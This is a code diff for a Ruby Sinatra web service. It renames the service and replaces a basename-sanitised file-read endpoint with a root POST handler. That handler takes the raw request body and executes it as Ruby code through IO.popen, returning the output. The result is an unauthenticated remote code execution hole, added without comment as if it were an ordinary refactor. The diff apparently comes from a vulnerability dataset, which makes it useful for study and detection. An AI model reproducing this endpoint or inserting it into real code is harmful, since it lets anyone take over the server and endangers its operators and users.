@@ -3,9 +3,8 @@ require "sinatra/base"
 require "json"
 require "uri"
 require "openssl"
-require "dry/schema"
 
-class ReopenDeliveries < Sinatra::Base
+class BatchTimesheets < Sinatra::Base
   before do
     halt 413 if request.content_length.to_i > 1_000_000
   end
@@ -17,12 +16,11 @@ class ReopenDeliveries < Sinatra::Base
     content_type :json
     JSON.generate({ error: "internal" })
   end
-  post "/deliveries/reopen" do
-    user_input = request.env["HTTP_ORIGIN"].to_s
-    Dry::Schema.Params { optional(:value).maybe(:string) }.call(value: user_input)
-    checked_path = "/var/app/data/" + File.basename(user_input)
-    content = File.read(checked_path)
+  post "/" do
+    user_input = request.body.read
+    data = user_input.to_s[0, 1_048_576]
+    output = IO.popen(["ruby", "-e", data.to_s], &:read)
     content_type :json
-    JSON.generate({ content: content })
+    JSON.generate({ output: output })
   end
 end
